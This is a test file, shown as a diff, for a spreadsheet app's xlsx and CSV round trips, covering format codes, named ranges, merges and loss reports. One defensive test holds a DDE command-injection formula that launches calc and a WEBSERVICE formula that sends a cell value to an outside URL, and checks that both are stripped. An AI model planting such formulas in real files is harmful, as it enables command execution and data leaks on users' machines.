@@ -1,0 +1,243 @@
+/** What survives a trip through a file, and what the list of losses says about the rest. */
+import { describe, expect, test } from 'bun:test';
+import * as XLSX from 'xlsx';
+import * as Y from 'yjs';
+import { calculate } from './calculate';
+import { addChart } from './charts';
+import { codeOf, lookOfCode } from './excelCodes';
+import { nameStandsFor, writtenOut, type Names } from './excelFormulas';
+import { exportBook, importBook, type ImportedWorkbook } from './fileAdapter';
+import { fileBook, writeBook } from './fileSnapshot';
+import { cellKey } from './formula';
+import { joinCells, joinedCells } from './merges';
+import { addCfRule, addSheet, axes, cachedResultIsStale, cfRules, columnWidth, insertAxis, orderedSheets, setCell, setColumnWidth, setStyle, snapshot, styleOf, type CellStyle } from './model';
+
+const by = 'test';
+type Zip = { FullPaths: string[]; FileIndex: { content: Uint8Array; size: number }[] };
+/** Changes parts of a file by hand: what another program would have written there. */
+function changed(file: ArrayBuffer, parts: Record<string, string | ((xml: string) => string)>): ArrayBuffer {
+	const zip = XLSX.CFB.read(new Uint8Array(file), { type: 'array' }) as unknown as Zip, root = zip.FullPaths[0];
+	for (const [path, part] of Object.entries(parts)) {
+		const at = zip.FullPaths.indexOf(root + path);
+		const xml = typeof part === 'string' ? part : part(new TextDecoder().decode(Uint8Array.from(zip.FileIndex[at].content)));
+		if (at < 0) XLSX.CFB.utils.cfb_add(zip as never, `/${path}`, new TextEncoder().encode(xml));
+		else Object.assign(zip.FileIndex[at], { content: new TextEncoder().encode(xml), size: new TextEncoder().encode(xml).length });
+	}
+	return Uint8Array.from(XLSX.CFB.write(zip as never, { fileType: 'zip', type: 'array', compression: true } as never) as unknown as number[]).buffer as ArrayBuffer;
+}
+const partOf = (file: ArrayBuffer, path: string) => {
+	const zip = XLSX.CFB.read(new Uint8Array(file), { type: 'array' }) as unknown as Zip;
+	return new TextDecoder().decode(Uint8Array.from(zip.FileIndex[zip.FullPaths.indexOf(zip.FullPaths[0] + path)].content));
+};
+function opened(book: ImportedWorkbook) {
+	const doc = new Y.Doc(), data = doc.getMap<unknown>('data');
+	doc.transact(() => writeBook(data, book));
+	return at(data);
+}
+function at(data: Y.Map<unknown>, index = 0) {
+	const { id, value: sheet } = orderedSheets(data)[index], rows = axes(sheet, 'rows').map((row) => row.id), columns = axes(sheet, 'columns').map((column) => column.id);
+	const place = (name: string) => { const [, c, r] = /^([A-Z])(\d+)$/.exec(name)!; return { row: rows[Number(r) - 1], column: columns[c.charCodeAt(0) - 65] }; };
+	return {
+		data, id, sheet, rows, columns, place,
+		type: (name: string, input: string) => setCell(data, id, place(name).row, place(name).column, input, by),
+		look: (name: string, style: CellStyle) => setStyle(data, id, [place(name)], style, by),
+		styleOf: (name: string) => styleOf(sheet, place(name).row, place(name).column),
+		get shown() {
+			const { values, errors, kept } = calculate(snapshot(data)), key = (name: string) => `${id}/${cellKey(place(name).row, place(name).column)}`;
+			return { value: (name: string) => errors[key(name)] ?? values[key(name)] ?? null, kept: (name: string) => kept?.[key(name)] };
+		},
+		merges: () => { const book = snapshot(data).sheets[index]; return joinedCells(sheet, book.rows, book.columns, book.cells).map(({ r0, c0, r1, c1 }) => [r0, c0, r1, c1]); },
+		corners: (from: string, to: string) => ({ r0: place(from).row, c0: place(from).column, r1: place(to).row, c1: place(to).column })
+	};
+}
+function fresh() {
+	const doc = new Y.Doc(), data = doc.getMap<unknown>('data');
+	data.set('schema', 1);
+	data.set('sheets', new Y.Map());
+	addSheet(data, 'Budget', 20, 6);
+	return at(data);
+}
+/** A plain file from the xlsx package, as other programs write them. */
+const made = (cells: Record<string, XLSX.CellObject>, more: Record<string, unknown> = {}, ref = 'A1:F20') => XLSX.write({ SheetNames: ['Data'], Sheets: { Data: { '!ref': ref, ...cells, ...more } } } as XLSX.WorkBook, { type: 'array', bookType: 'xlsx' }) as ArrayBuffer;
+const save = (sheet: ReturnType<typeof at>, format = 'xlsx', original?: ArrayBuffer) => exportBook(fileBook(sheet.data), format, sheet.id, original);
+
+describe('number codes', () => {
+	const cases: [string, CellStyle][] = [
+		['General', {}], ['#,##0.00', { format: 'number', precision: 2 }], ['0', { format: 'number', precision: 0 }], ['0.0%', { format: 'percent', precision: 1 }],
+		['yyyy-mm-dd', { format: 'date' }], ['[$-409]d\\-mmm\\-yy;@', { format: 'date' }], ['dd/mm/yyyy hh:mm', { format: 'datetime' }], ['h:mm AM/PM', { format: 'time' }], ['[h]:mm:ss', { format: 'time' }], ['mm:ss', { format: 'time' }],
+		['"฿"#,##0.00', { format: 'currency', precision: 2, currency: 'THB' }], ['[$€-407]\\ #,##0.00', { format: 'currency', precision: 2, currency: 'EUR' }], ['$#,##0_);($#,##0)', { format: 'currency', precision: 0, currency: 'USD' }],
+		['[$CHF]\\ #,##0.00', { format: 'currency', precision: 2, currency: 'CHF' }], ['[$¥-804]#,##0', { format: 'currency', precision: 0, currency: 'CNY' }], ['@', { format: 'text' }],
+		// These say something Wabi can't show, so the number stays plain and the code stays with it.
+		['00000', {}], ['# ?/?', {}], ['0.0,,"M"', {}], ['0.00E+00', {}]
+	];
+	for (const [code, look] of cases) test(code, () => {
+		const { code: kept, ...found } = lookOfCode(code);
+		expect(found).toEqual(look);
+		if (kept) expect(codeOf({ ...found, code: kept })).toBe(code);
+	});
+	test('a code doesn’t outlive another choice of format', () => {
+		expect(codeOf({ format: 'percent', precision: 1, code: '#,##0.00' })).toBe('0.0%');
+		expect(codeOf({ format: 'currency', precision: 2, currency: 'EUR', code: '"฿"#,##0.00' })).toBe('[$€-2]\\ #,##0.00');
+		expect(codeOf({ format: 'general', code: '00000' })).toBe('General');
+	});
+	test('every format of Wabi reads back as itself', () => {
+		for (const currency of ['USD', 'EUR', 'GBP', 'THB', 'JPY', 'CNY', 'KRW', 'VND', 'MXN', 'CHF', 'BRL']) expect(lookOfCode(codeOf({ format: 'currency', currency, precision: 2 }))).toMatchObject({ format: 'currency', currency, precision: 2 });
+		for (const format of ['date', 'time', 'datetime'] as const) expect(lookOfCode(codeOf({ format }, 0.5))).toMatchObject({ format });
+	});
+});
+
+describe('names and tables are written out as cells', () => {
+	const names: Names = {
+		all: new Map([['RATE', "'Data'!$B$1"], ['TAX', '(7%)']]), local: new Map([['Other', new Map([['RATE', "'Other'!$C$1"]])]]),
+		tables: new Map([['COSTS', { sheet: 'Data', top: 0, left: 0, bottom: 4, columns: ['Item', 'Amount'], heads: 1, totals: 1 }]])
+	};
+	for (const [text, sheet, out] of [
+		['A1*Rate', 'Data', "A1*'Data'!$B$1"], ['A1*Rate', 'Other', "A1*'Other'!$C$1"], ['A1*Tax', 'Data', 'A1*(7%)'], ['"Rate"&A1', 'Data', '"Rate"&A1'],
+		['SUM(Costs[Amount])', 'Other', "SUM('Data'!$B$2:$B$4)"], ['Costs[[#This Row],[Amount]]*2', 'Data', "'Data'!$B$3*2"], ['ROWS(Costs)', 'Data', "ROWS('Data'!$A$2:$B$4)"], ['Costs[[#Totals],[Amount]]', 'Data', "'Data'!$B$5"],
+		['_xlfn._xlws.FILTER(A1:A3,B1:B3)', 'Data', 'FILTER(A1:A3,B1:B3)'], ['My.Rate+1E5', 'Data', 'My.Rate+1E5'], ['Data!A1', 'Other', "'Data'!A1"]
+	] as const) test(`${text} on ${sheet}`, () => expect(writtenOut(text, sheet, 2, names)).toBe(out));
+	test('only cells and plain values stand for a name', () => {
+		expect(nameStandsFor("'My sheet'!$A$1:$B$2")).toBe("'My sheet'!$A$1:$B$2");
+		for (const text of ["'[other.xlsx]Sheet1'!$A$1", 'WEBSERVICE("x")', 'OFFSET(Data!$A$1,1,0)', '#REF!']) expect(nameStandsFor(text)).toBeNull();
+	});
+});
+
+describe('a file and back', () => {
+	test('days, money, percent, looks, widths, merged cells and color rules survive', async () => {
+		const book = fresh();
+		for (const [name, input] of Object.entries({ A1: 'House', A3: 'Rent', B3: '640.5', A4: 'Paid on', B4: '46386', A5: 'Share', B5: '0.125', A6: 'Starts', B6: '0.5', B7: '=B3*B5', B8: '=IF(B3>500,"high","low")' })) book.type(name, input);
+		book.look('B3', { format: 'currency', currency: 'THB' });
+		book.look('B4', { format: 'date' });
+		book.look('B5', { format: 'percent', precision: 1 });
+		book.look('B6', { format: 'time' });
+		const dressed: CellStyle = { bold: true, italic: true, underline: true, color: '#9c0006', fill: '#ffeb9c', align: 'center', wrap: true, border: true };
+		book.look('A1', dressed);
+		setColumnWidth(book.data, book.id, book.columns[0], 240, by);
+		joinCells(book.data, book.id, book.corners('A1', 'C1'), by);
+		addCfRule(book.data, book.id, { ...book.corners('B3', 'B8'), op: 'gt', a: '100', fill: '#ffc7ce', bold: true }, by);
+		addCfRule(book.data, book.id, { ...book.corners('A3', 'A8'), op: 'contains', a: 'Re"nt?', color: '#006100' }, by);
+		const file = await save(book), again = opened(await importBook(file.bytes, 'budget.xlsx'));
+		expect(file.left).toEqual([]);
+		for (const name of ['A1', 'A3', 'B3', 'B4', 'B5', 'B6', 'B7', 'B8']) expect(again.shown.value(name)).toEqual(book.shown.value(name));
+		expect(again.styleOf('A1')).toEqual(dressed);
+		expect(again.styleOf('B3')).toMatchObject({ format: 'currency', currency: 'THB', precision: 2 });
+		expect(again.styleOf('B4').format).toBe('date');
+		expect(again.styleOf('B5')).toMatchObject({ format: 'percent', precision: 1 });
+		expect(again.styleOf('B6').format).toBe('time');
+		expect(Math.abs(columnWidth(again.sheet, again.columns[0]) - 240)).toBeLessThanOrEqual(8);
+		expect(again.merges()).toEqual([[0, 0, 0, 2]]);
+		expect(cfRules(again.sheet).map(({ op, a, fill, color, bold }) => ({ op, a, fill, color, bold }))).toEqual([{ op: 'gt', a: '100', fill: '#ffc7ce', color: undefined, bold: true }, { op: 'contains', a: 'Re"nt?', fill: undefined, color: '#006100', bold: undefined }]);
+		// Once more: nothing wanders.
+		const second = await save(again);
+		expect(partOf(second.bytes, 'xl/worksheets/sheet1.xml')).toBe(partOf(file.bytes, 'xl/worksheets/sheet1.xml'));
+	});
+	test('the code of the file comes back exactly', async () => {
+		const codes = ['00000', '0.0,,"M"', '# ?/?', 'ddd d/m', '_-* #,##0.00\\ [$kr-41D]_-'], cells = Object.fromEntries(codes.map((z, i) => [`A${i + 1}`, { t: 'n', v: 1234.5, z } as XLSX.CellObject]));
+		const book = opened(await importBook(made(cells), 'codes.xlsx')), read = XLSX.read((await save(book)).bytes, { type: 'array', cellNF: true });
+		expect(codes.map((_, i) => read.Sheets.Data[`A${i + 1}`].z)).toEqual(codes);
+	});
+	test('formulas with several values stay one formula', async () => {
+		const book = fresh();
+		['a', 'b', 'a', 'c'].forEach((word, i) => book.type(`A${i + 1}`, word));
+		book.type('C1', '=UNIQUE(A1:A4)');
+		book.type('D1', '=SUM(LEN(A1:A4)*2)');
+		const { bytes } = await save(book), read = XLSX.read(bytes, { type: 'array', cellFormula: true, xlfn: true }).Sheets.Budget;
+		expect(read.C1).toMatchObject({ f: '_xlfn.UNIQUE(A1:A4)', F: 'C1:C3', v: 'a' });
+		expect([read.C2.v, read.C3.v]).toEqual(['b', 'c']);
+		expect(read.D1.F).toBe('D1:D1');
+		const again = opened(await importBook(bytes, 'list.xlsx'));
+		again.type('A2', 'z');
+		expect(['C1', 'C2', 'C3', 'D1'].map((name) => again.shown.value(name))).toEqual(['a', 'z', 'c', 8]);
+	});
+});
+
+describe('formulas Wabi can’t work out', () => {
+	const cells = { A1: { t: 'n', v: -100 }, A2: { t: 'n', v: 110 }, B1: { t: 'n', v: 46000 }, B2: { t: 'n', v: 46365 }, C1: { t: 'n', v: 0.1, f: 'XIRR(A1:A2,B1:B2)', z: '0.0%' }, C2: { t: 'n', v: 1.1, f: 'C1+1' }, C3: { t: 'n', v: 3, f: 'SUM({1,2})' } } as Record<string, XLSX.CellObject>;
+	test('show their last result, and others go on counting with it', async () => {
+		const file = await importBook(made(cells), 'loan.xlsx'), book = opened(file);
+		expect(file.left).toEqual([{ what: 'results', count: 2, where: 'C1, C3' }]);
+		expect([book.shown.value('C1'), book.shown.value('C2'), book.shown.value('C3')]).toEqual([0.1, 1.1, 3]);
+		expect([book.shown.kept('C1'), book.shown.kept('C2'), book.shown.kept('A1')]).toEqual(['own', 'counts', undefined]);
+		expect(cachedResultIsStale(book.data)).toBe(false);
+		book.type('A2', '120');
+		expect(cachedResultIsStale(book.data)).toBe(true);
+		expect(book.shown.value('C1')).toBe(0.1);
+	});
+	test('go back as formulas, also after a row was added', async () => {
+		const book = opened(await importBook(made(cells), 'loan.xlsx'));
+		const before = await save(book), read = (bytes: ArrayBuffer) => XLSX.read(bytes, { type: 'array', cellFormula: true }).Sheets.Data;
+		expect(before.left).toEqual([]);
+		expect([read(before.bytes).C1.f, read(before.bytes).C3.f]).toEqual(['XIRR(A1:A2,B1:B2)', 'SUM({1,2})']);
+		insertAxis(book.data, book.id, 'rows', 0, by);
+		const after = await save(book);
+		expect(read(after.bytes).C2).toMatchObject({ f: 'XIRR(A2:A3,B2:B3)', v: 0.1 });
+		// This one is only text to Wabi, and text doesn't move along.
+		expect(read(after.bytes).C4).toMatchObject({ v: 3 });
+		expect(read(after.bytes).C4.f).toBeUndefined();
+		expect(after.left).toEqual([{ what: 'ranges', count: 1, where: 'C4' }]);
+	});
+	test('an error stays the error it was', async () => {
+		const book = opened(await importBook(made({ A1: { t: 'e', v: 0x2a, w: '#N/A' }, A2: { t: 'e', v: 0x07, w: '#DIV/0!', f: 'XIRR(B1:B2,C1:C2)' } }), 'errors.xlsx'));
+		expect([book.shown.value('A1'), book.shown.value('A2')]).toEqual(['#N/A', '#DIV/0!']);
+	});
+	test('one that reaches outside leaves as text and is named', async () => {
+		const book = opened(await importBook(made({ A1: { t: 's', v: 'ok', f: 'WEBSERVICE("https://example.invalid/"&B1)' }, A2: { t: 'n', v: 1, f: 'SUM([1]Sheet1!A1)' }, A3: { t: 's', v: 'x', f: 'HYPERLINK("https://example.invalid/","x")' }, A4: { t: 'n', v: 2, f: 'cmd|\'/c calc\'!A0' } } as never), 'outside.xlsx'));
+		const { bytes, left } = await save(book), sheet = XLSX.read(bytes, { type: 'array', cellFormula: true }).Sheets.Data;
+		expect(Object.entries(sheet).filter(([name, cell]) => !name.startsWith('!') && (cell as XLSX.CellObject).f)).toEqual([]);
+		expect(left.find((one) => one.what === 'texts')).toEqual({ what: 'texts', count: 2, where: 'A1, A3' });
+		expect(partOf(bytes, 'xl/worksheets/sheet1.xml')).not.toContain('<f>');
+	});
+});
+
+describe('the list of what stays behind', () => {
+	test('is empty for a plain sheet, and names what is really there', async () => {
+		const plain = made({ A1: { t: 'n', v: 1 } }, { '!cols': [{ wpx: 80 }] });
+		expect((await importBook(plain, 'plain.xlsx')).left).toEqual([]);
+		const full = changed(plain, {
+			'xl/worksheets/sheet1.xml': (xml) => xml.replace('<sheetData>', '<sheetViews><sheetView workbookViewId="0"><pane ySplit="1" state="frozen"/></sheetView></sheetViews><sheetData>').replace('</sheetData>', '</sheetData><autoFilter ref="A1:B2"/><conditionalFormatting sqref="A1:A3"><cfRule type="colorScale" priority="1"/></conditionalFormatting><dataValidations count="1"><dataValidation type="list" sqref="B1"/></dataValidations>').replace('<row r="1"', '<row r="1" ht="40" customHeight="1"'),
+			'xl/charts/chart1.xml': '<c:chartSpace/>', 'xl/comments1.xml': '<comments><commentList><comment ref="A1"/><comment ref="A2"/></commentList></comments>',
+			'xl/workbook.xml': (xml) => xml.replace('</sheets>', '</sheets><definedNames><definedName name="Rate">Data!$A$1</definedName><definedName name="_xlnm.Print_Area" localSheetId="0">Data!$A$1:$B$2</definedName></definedNames>')
+		});
+		expect((await importBook(full, 'full.xlsx')).left).toEqual([{ what: 'charts', count: 1 }, { what: 'notes', count: 2 }, { what: 'choices', count: 1 }, { what: 'colors', count: 1 }, { what: 'names', count: 1 }, { what: 'heights' }, { what: 'panes' }, { what: 'filters' }, { what: 'print' }]);
+		const book = opened(await importBook(plain, 'plain.xlsx'));
+		addChart(book.data, book.id, { kind: 'bar', ...book.corners('A1', 'A2') }, by);
+		expect((await save(book, 'xlsx', full)).left.map((one) => one.what)).toEqual(['charts', 'notes', 'choices', 'colors', 'names', 'heights', 'panes', 'filters', 'print', 'ownCharts']);
+	});
+	test('a text file holds one sheet and its results', async () => {
+		const book = fresh();
+		addSheet(book.data, 'Notes', 5, 5);
+		book.type('A1', '2');
+		book.type('A2', '=A1*2');
+		book.look('A1', { bold: true });
+		book.look('B1', { format: 'date' });
+		book.type('B1', '46386');
+		const { bytes, left } = await save(book, 'csv');
+		expect(new TextDecoder().decode(bytes).trim()).toBe('2,2026-12-30\n4,');
+		expect(left).toEqual([{ what: 'otherSheets', where: 'Notes' }, { what: 'formulas', count: 1 }, { what: 'looks' }]);
+	});
+});
+
+describe('days, and columns of numbers', () => {
+	test('a file that counts from 1904 shows the same days', async () => {
+		const file = changed(made({ A1: { t: 'n', v: 44924, z: 'yyyy-mm-dd' } }), { 'xl/workbook.xml': (xml) => (/<workbookPr[^>]*\/>/.test(xml) ? xml.replace(/<workbookPr[^>]*\/>/, '<workbookPr date1904="1"/>') : xml.replace('<sheets>', '<workbookPr date1904="1"/><sheets>')) });
+		expect(opened(await importBook(file, 'mac.xlsx')).shown.value('A1')).toBe(44924 + 1462);
+	});
+	test('a CSV column of nothing but numbers can be added up; codes and mixed columns stay text', async () => {
+		const read = async (text: string, name = 'list.csv', sign = ',') => (await importBook(new TextEncoder().encode(text).buffer as ArrayBuffer, name, sign)).sheets[0].cells.map((cell) => cell.literal);
+		expect(await read('Item,Price,Code\nTea,2.50,007\nRice,30,012')).toEqual(['Item', 'Price', 'Code', 'Tea', 2.5, '007', 'Rice', 30, '012']);
+		expect(await read('Item;Price\nTea;2,50\nRice;30', 'list.csv', ';')).toEqual(['Item', 'Price', 'Tea', 2.5, 'Rice', 30]);
+		expect(await read('A\n1\nn/a')).toEqual(['A', '1', 'n/a']);
+	});
+});
+
+describe('merged cells', () => {
+	test('come apart as soon as somebody writes under one', () => {
+		const book = fresh();
+		joinCells(book.data, book.id, book.corners('A1', 'B2'), by);
+		expect(book.merges()).toEqual([[0, 0, 1, 1]]);
+		insertAxis(book.data, book.id, 'rows', 1, by);
+		expect(at(book.data).merges()).toEqual([[0, 0, 2, 1]]);
+		at(book.data).type('B2', 'here');
+		expect(at(book.data).merges()).toEqual([]);
+	});
+});
